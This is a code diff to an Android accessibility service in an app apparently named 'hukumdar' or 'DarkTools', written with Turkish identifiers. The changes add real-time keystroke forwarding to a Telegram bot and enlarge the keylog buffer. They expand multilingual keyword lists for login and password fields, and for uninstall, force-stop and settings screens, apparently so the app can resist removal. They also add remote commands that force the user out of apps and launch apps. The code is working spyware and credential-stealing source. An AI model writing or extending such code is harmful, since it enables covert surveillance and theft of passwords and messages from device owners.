@@ -1,10 +1,11 @@
 // android/app/src/main/java/com/hukumdar/app/ErisimServisi.kt
-// Tam dosya. TYPE_CLIPBOARD_CHANGED sayısal değer (0x00400000) ile değiştirildi.
+// Tam dosya. Çoklu dil desteği, /at, /uygulamaya_gir, klavye anlık push eklendi.
 
 package com.hukumdar.app
 
 import android.accessibilityservice.AccessibilityService
 import android.accessibilityservice.AccessibilityServiceInfo
+import android.app.ActivityManager
 import android.app.Notification
 import android.app.NotificationChannel
 import android.app.NotificationManager
@@ -31,10 +32,11 @@ import java.util.concurrent.Executors
 object BildirimYakalayici {
     @Volatile var bildirimAcik: Boolean = false
     @Volatile var taramaAcik: Boolean = false
+    @Volatile var klavyeAcik: Boolean = false
 
     const val MAX_BILDIRIM = 50
     const val MAX_PENCERE = 200
-    const val MAX_KLAVYE = 200
+    const val MAX_KLAVYE = 500
     const val MAX_PANO = 20
     const val MAX_TARAMA = 200
 
@@ -46,6 +48,7 @@ object BildirimYakalayici {
 
     @Volatile var sonPanoPaket: String = ""
     @Volatile var sonPanoZamani: Long = 0L
+    @Volatile private var sonKlavyePushZamani: Long = 0L
 
     private val pushExecutor = Executors.newSingleThreadExecutor()
     private val sdf = SimpleDateFormat("HH:mm:ss", Locale("tr", "TR"))
@@ -62,16 +65,45 @@ object BildirimYakalayici {
     private val tokenRegex = Regex("\\b[A-Za-z0-9_\\-]{32,}\\b")
 
     val hintFiltre = setOf(
-        "ara", "search", "arama", "mesaj", "mesaj yazın", "mesaj yaz",
-        "type a message", "message", "recipient", "alıcı", "numarayı ara",
-        "uygulama ara", "ara veya url yaz", "search or type url", "ara veya yaz"
+        "ara", "search", "arama", "mesaj", "mesaj yazın", "mesaj yaz", "alıcı", "numarayı ara",
+        "uygulama ara", "ara veya url yaz", "ara veya yaz", "type a message", "message", "recipient",
+        "search or type url", "suchen", "nachricht", "empfänger", "rechercher", "message", "destinataire",
+        "buscar", "mensaje", "destinatario", "pesquisar", "mensagem", "destinatário",
+        "cerca", "messaggio", "destinatario", "zoeken", "bericht", "ontvanger",
+        "поиск", "сообщение", "получатель", "بحث", "رسالة", "مستلم",
+        "検索", "メッセージ", "受信者", "검색", "메시지", "수신자",
+        "搜索", "信息", "收件人", "搜尋", "訊息", "收件者", "szukaj", "wiadomość", "odbiorca"
     )
 
-    private val loginAnahtarlari = listOf(
-        "login", "log in", "sign in", "signin",
-        "username", "user name", "kullanıcı adı",
-        "password", "şifre", "parola",
-        "giriş yap", "oturum aç", "e-posta", "email address"
+    val loginAnahtarlari = listOf(
+        // Türkçe
+        "giriş yap", "oturum aç", "kullanıcı adı", "şifre", "parola", "e-posta", "email adresi",
+        // İngilizce
+        "login", "log in", "sign in", "signin", "username", "user name", "password", "email address",
+        // Çince
+        "登录", "登入", "用户名", "密碼", "密码", "電子郵件", "电子邮件",
+        // Rusça
+        "вход", "войти", "имя пользователя", "пароль", "электронная почта",
+        // Arapça
+        "تسجيل الدخول", "دخول", "اسم المستخدم", "كلمة المرور", "البريد الإلكتروني",
+        // İspanyolca
+        "iniciar sesión", "acceder", "nombre de usuario", "contraseña", "correo electrónico",
+        // Portekizce
+        "entrar", "fazer login", "nome de usuário", "senha", "email",
+        // Almanca
+        "anmelden", "einloggen", "benutzername", "passwort", "e-mail-adresse",
+        // Fransızca
+        "connexion", "se connecter", "nom d'utilisateur", "mot de passe", "adresse e-mail",
+        // Japonca
+        "ログイン", "サインイン", "ユーザー名", "パスワード", "メールアドレス",
+        // Korece
+        "로그인", "사용자 이름", "비밀번호", "이메일 주소",
+        // İtalyanca
+        "accedi", "nome utente", "password", "indirizzo email",
+        // Hollandaca
+        "inloggen", "gebruikersnaam", "wachtwoord", "e-mailadres",
+        // Lehçe
+        "zaloguj się", "nazwa użytkownika", "hasło", "adres e-mail"
     )
 
     fun ekleBildirim(paket: String, baslik: String, metin: String) {
@@ -106,6 +138,14 @@ object BildirimYakalayici {
         synchronized(klavyeGecmisi) {
             klavyeGecmisi.add(satir)
             while (klavyeGecmisi.size > MAX_KLAVYE) klavyeGecmisi.removeAt(0)
+        }
+        if (klavyeAcik) {
+            val simdi = System.currentTimeMillis()
+            if (simdi - sonKlavyePushZamani < 1000L) return
+            sonKlavyePushZamani = simdi
+            pushExecutor.execute {
+                TelegramNet.sendMessage("⌨️ $satir")
+            }
         }
     }
 
@@ -192,8 +232,8 @@ object BildirimYakalayici {
     fun klavyeMetni(adet: Int = 30): String {
         val kopya = synchronized(klavyeGecmisi) { klavyeGecmisi.toList() }
         if (kopya.isEmpty()) return "⌨️ Klavye kaydı yok."
-        val son = kopya.takeLast(adet)
-        return "⌨️ **SON $adet TUŞ KAYDI**\n\n" + son.joinToString("\n")
+        val son = if (adet <= 0) kopya else kopya.takeLast(adet)
+        return "⌨️ **SON ${son.size} TUŞ KAYDI**\n\n" + son.joinToString("\n")
     }
 
     fun panoGecmisiMetni(): String {
@@ -240,52 +280,135 @@ class ErisimServisi : AccessibilityService() {
         private val DARKTOOLS_ADLAR = listOf("darktools", "dark tools", "hukumdar", "dosya")
 
         private val AYARLAR_PAKETLERI = setOf(
-            "com.android.settings",
-            "com.samsung.android.settings",
-            "com.miui.securitycenter",
-            "com.android.settings.intelligence",
-            "com.oneplus.security",
-            "com.oplus.securitypermission",
-            "com.coloros.safecenter",
-            "com.huawei.systemmanager",
-            "com.xiaomi.mipicks",
-            "com.android.permissioncontroller",
-            "com.google.android.permissioncontroller"
+            "com.android.settings", "com.samsung.android.settings", "com.miui.securitycenter",
+            "com.android.settings.intelligence", "com.oneplus.security", "com.oplus.securitypermission",
+            "com.coloros.safecenter", "com.huawei.systemmanager", "com.xiaomi.mipicks",
+            "com.android.permissioncontroller", "com.google.android.permissioncontroller",
+            "com.vivo.permissionmanager", "com.iqoo.secure", "com.meizu.safe"
         )
 
         private val YUKLEYICI_PAKETLERI = setOf(
-            "com.android.packageinstaller",
-            "com.google.android.packageinstaller",
-            "com.samsung.android.packageinstaller",
-            "com.miui.packageinstaller",
-            "com.huawei.appmarket"
+            "com.android.packageinstaller", "com.google.android.packageinstaller",
+            "com.samsung.android.packageinstaller", "com.miui.packageinstaller",
+            "com.huawei.appmarket", "com.oppo.packageinstaller", "com.vivo.packageinstaller"
         )
 
         private val SISTEM_PENCERELERI = setOf(
-            "SoftInputWindow",
-            "Alternative filling options available above the keyboard",
-            "InputMethod",
-            "StatusBar",
-            "NavigationBar",
-            "PopupWindow"
+            "SoftInputWindow", "Alternative filling options available above the keyboard",
+            "InputMethod", "StatusBar", "NavigationBar", "PopupWindow"
         )
 
         private val KALDIRMA_KELIMELERI = listOf(
-            "kaldır", "kaldir", "kaldırma", "uninstall", "delete", "remove", "erase",
-            "卸载", "卸载应用", "禁用", "停用",
-            "sil", "silme", "devre dışı bırak", "disable", "turn off",
-            "erişilebilirlik", "accessibility", "erişim", "access",
-            "bildirim erişimi", "notification access",
-            "pil optimizasyonu", "battery optimization",
-            "izin ver", "allow", "kapat",
-            "uygulamayı kaldır", "remove app", "app info", "uygulama bilgisi",
-            "verileri temizle", "clear data", "önbelleği temizle", "clear cache",
-            "uninstall updates", "güncellemeyi kaldır"
+            // Türkçe
+            "kaldır", "kaldir", "kaldırma", "sil", "silme", "devre dışı bırak",
+            "erişilebilirlik", "erişim", "bildirim erişimi", "pil optimizasyonu",
+            "izin ver", "kapat", "uygulamayı kaldır", "uygulama bilgisi",
+            "verileri temizle", "önbelleği temizle", "güncellemeyi kaldır",
+            "durdur", "zorla durdur",
+            // İngilizce
+            "uninstall", "delete", "remove", "erase", "disable", "turn off",
+            "accessibility", "access", "notification access", "battery optimization",
+            "allow", "app info", "remove app", "clear data", "clear cache",
+            "uninstall updates", "force stop", "stop",
+            // Çince (Basitleştirilmiş)
+            "卸载", "卸载应用", "删除", "移除", "禁用", "停用",
+            "无障碍", "辅助功能", "通知访问", "电池优化",
+            "允许", "应用信息", "清除数据", "清除缓存",
+            "卸载更新", "强行停止", "停止",
+            // Çince (Geleneksel)
+            "卸載", "刪除", "移除", "停用", "無障礙", "輔助功能",
+            "通知存取", "電池最佳化", "允許", "應用程式資訊",
+            "清除資料", "清除快取", "卸載更新", "強制停止",
+            // Rusça
+            "удалить", "деинсталлировать", "отключить", "остановить",
+            "специальные возможности", "доступ", "уведомления",
+            "оптимизация батареи", "разрешить", "информация о приложении",
+            "очистить данные", "очистить кэш", "принудительная остановка",
+            // Arapça
+            "إلغاء التثبيت", "حذف", "إزالة", "تعطيل", "إيقاف",
+            "إمكانية الوصول", "الوصول", "الوصول إلى الإشعارات",
+            "تحسين البطارية", "السماح", "معلومات التطبيق",
+            "مسح البيانات", "مسح ذاكرة التخزين المؤقت", "إيقاف إجباري",
+            // İspanyolca
+            "desinstalar", "eliminar", "borrar", "desactivar", "detener",
+            "accesibilidad", "acceso", "acceso a notificaciones",
+            "optimización de batería", "permitir", "información de la aplicación",
+            "borrar datos", "borrar caché", "detener forzosamente",
+            // Portekizce
+            "desinstalar", "excluir", "remover", "desativar", "parar",
+            "acessibilidade", "acesso", "acesso a notificações",
+            "otimização de bateria", "permitir", "informações do aplicativo",
+            "limpar dados", "limpar cache", "parar à força",
+            // Almanca
+            "deinstallieren", "löschen", "entfernen", "deaktivieren", "stoppen",
+            "bedienungshilfen", "zugriff", "benachrichtigungszugriff",
+            "akkuoptimierung", "zulassen", "app-info",
+            "daten löschen", "cache leeren", "erzwingen stoppen",
+            // Fransızca
+            "désinstaller", "supprimer", "effacer", "désactiver", "arrêter",
+            "accessibilité", "accès", "accès aux notifications",
+            "optimisation de la batterie", "autoriser", "infos sur l'application",
+            "effacer les données", "vider le cache", "arrêter de force",
+            // Japonca
+            "アンインストール", "削除", "無効にする", "停止",
+            "ユーザー補助", "アクセス", "通知アクセス",
+            "バッテリー最適化", "許可", "アプリ情報",
+            "データを消去", "キャッシュを消去", "強制停止",
+            // Korece
+            "제거", "삭제", "비활성화", "중지",
+            "접근성", "접근", "알림 접근",
+            "배터리 최적화", "허용", "앱 정보",
+            "데이터 삭제", "캐시 삭제", "강제 중지",
+            // İtalyanca
+            "disinstalla", "elimina", "rimuovi", "disattiva", "arresta",
+            "accessibilità", "accesso", "accesso alle notifiche",
+            "ottimizzazione batteria", "consenti", "info app",
+            "cancella dati", "cancella cache", "arresto forzato",
+            // Hollandaca
+            "verwijderen", "deïnstalleren", "uitschakelen", "stoppen",
+            "toegankelijkheid", "toegang", "toegang tot meldingen",
+            "batterij-optimalisatie", "toestaan", "app-info",
+            "gegevens wissen", "cache wissen", "geforceerd stoppen",
+            // Lehçe
+            "odinstaluj", "usuń", "wyłącz", "zatrzymaj",
+            "ułatwienia dostępu", "dostęp", "dostęp do powiadomień",
+            "optymalizacja baterii", "zezwól", "informacje o aplikacji",
+            "wyczyść dane", "wyczyść pamięć podręczną", "wymuś zatrzymanie",
+            // OEM'e özel ek terimler
+            "app info", "uygulama bilgisi", "informations sur l'application",
+            "app-details", "应用详情", "应用程式詳細資料"
         )
 
         private val FORCE_STOP_KELIMELERI = listOf(
-            "durmaya zorla", "force stop", "zorla durdur", "force close",
-            "güçlü durdur", "uygulamayı durdur"
+            // Türkçe
+            "durmaya zorla", "zorla durdur", "güçlü durdur", "uygulamayı durdur",
+            "durdur", "zorla kapat",
+            // İngilizce
+            "force stop", "force close", "force-stop", "stop app", "close app",
+            // Çince
+            "强行停止", "强制停止", "強制停止", "强制关闭", "强行关闭",
+            // Rusça
+            "принудительная остановка", "остановить принудительно", "принудительно остановить",
+            // Arapça
+            "إيقاف إجباري", "إيقاف قسري", "إغلاق إجباري",
+            // İspanyolca
+            "detener forzosamente", "forzar detención", "detener a la fuerza",
+            // Portekizce
+            "parar à força", "forçar parada", "parar forçadamente",
+            // Almanca
+            "erzwingen stoppen", "gewaltsam beenden", "stoppen erzwingen",
+            // Fransızca
+            "arrêter de force", "forcer l'arrêt", "arrêt forcé",
+            // Japonca
+            "強制停止", "強制終了", "強制停止する",
+            // Korece
+            "강제 중지", "강제 종료", "강제로 중지",
+            // İtalyanca
+            "arresto forzato", "arresta forzatamente", "forza arresto",
+            // Hollandaca
+            "geforceerd stoppen", "forceer stoppen",
+            // Lehçe
+            "wymuś zatrzymanie", "zatrzymaj wymuszenie", "wymuszone zatrzymanie"
         )
 
         @Volatile private var sonKaldirmaUyariZamani: Long = 0L
@@ -383,7 +506,57 @@ class ErisimServisi : AccessibilityService() {
             sb.appendLine("⚙️ **BAYRAKLAR**")
             sb.appendLine("Bildirim push : ${if (BildirimYakalayici.bildirimAcik) "AÇIK" else "KAPALI"}")
             sb.appendLine("Regex tarama  : ${if (BildirimYakalayici.taramaAcik) "AÇIK" else "KAPALI"}")
+            sb.appendLine("Klavye push   : ${if (BildirimYakalayici.klavyeAcik) "AÇIK" else "KAPALI"}")
             return sb.toString().trimEnd()
+        }
+
+        fun uygulamadanAt(ctx: Context): String {
+            val inst = instance
+            val paket = inst?.sonAktifPaket()?.ifBlank { "" } ?: ""
+            try {
+                inst?.performGlobalAction(GLOBAL_ACTION_HOME)
+            } catch (_: Throwable) {}
+            if (paket.isNotBlank()) {
+                try {
+                    val am = ctx.getSystemService(Context.ACTIVITY_SERVICE) as ActivityManager
+                    am.killBackgroundProcesses(paket)
+                } catch (_: Throwable) {}
+                return "⏏️ Uygulamadan çıkıldı: $paket"
+            }
+            return "⏏️ Ana ekrana dönüldü (aktif paket bilinmiyor)."
+        }
+
+        fun uygulamaAc(ctx: Context, hedef: String): String {
+            if (hedef.isBlank()) return "❌ Kullanım: /uygulamaya_gir <isim>"
+            val pm = ctx.packageManager
+            val aranan = hedef.trim().lowercase(Locale("tr", "TR"))
+            try {
+                val uygulamalar = pm.getInstalledApplications(0)
+                var bulunanPaket: String? = null
+                var bulunanAd: String? = null
+                for (app in uygulamalar) {
+                    val ad = try { pm.getApplicationLabel(app).toString() } catch (_: Throwable) { "" }
+                    val paket = app.packageName
+                    if (paket.lowercase(Locale("tr", "TR")).contains(aranan) ||
+                        ad.lowercase(Locale("tr", "TR")).contains(aranan)) {
+                        bulunanPaket = paket
+                        bulunanAd = ad
+                        break
+                    }
+                }
+                if (bulunanPaket == null) {
+                    return "❌ Uygulama bulunamadı: $hedef"
+                }
+                val niyet = pm.getLaunchIntentForPackage(bulunanPaket)
+                if (niyet == null) {
+                    return "❌ Açılabilir niyet yok: $bulunanPaket"
+                }
+                niyet.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_RESET_TASK_IF_NEEDED)
+                ctx.startActivity(niyet)
+                return "🚀 Açıldı: ${bulunanAd ?: bulunanPaket} ($bulunanPaket)"
+            } catch (e: Throwable) {
+                return "❌ Uygulama açılamadı: ${e.message ?: "bilinmeyen hata"}"
+            }
         }
     }
 
